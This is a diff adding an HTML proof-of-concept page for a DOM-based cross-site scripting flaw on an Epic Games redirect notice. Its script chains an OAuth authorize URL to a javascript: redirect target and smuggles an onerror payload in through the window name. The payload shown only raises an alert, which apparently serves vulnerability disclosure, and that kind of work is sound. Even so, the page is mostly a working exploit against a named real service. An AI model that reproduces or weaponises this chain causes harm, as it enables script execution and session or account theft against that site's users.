@@ -1,0 +1,14 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>PoC: DOM XSS on redirect.epicgames.com (legacy redirect notice)</title>
+<h1>PoC: DOM XSS on redirect.epicgames.com</h1>
+<p>Demonstrates that the legacy redirect notice accepts a javascript: destination. The payload only runs alert(document.domain). Click the button; the Epic OAuth page redirects to the legacy notice, which shows "CONTINUE TO EXTERNAL WEBSITE". Clicking it runs the alert.</p>
+<button id="go" style="font-size:24px;padding:20px">Open</button>
+<script>
+var inner = 'https://redirect.epicgames.com/%5Blocale%5D.html?redirectTo=' + encodeURIComponent('javascript:name');
+var u = 'https://www.epicgames.com/id/authorize?client_id=864c1b1601e94b4081a2c026ec10c2d5&response_type=code&prompt=none&state=zq8580k&redirect_uri=' + encodeURIComponent(inner);
+document.getElementById('go').onclick = function () {
+  window.open(u, '<img src=x onerror=alert(document.domain)>');
+};
+</script>
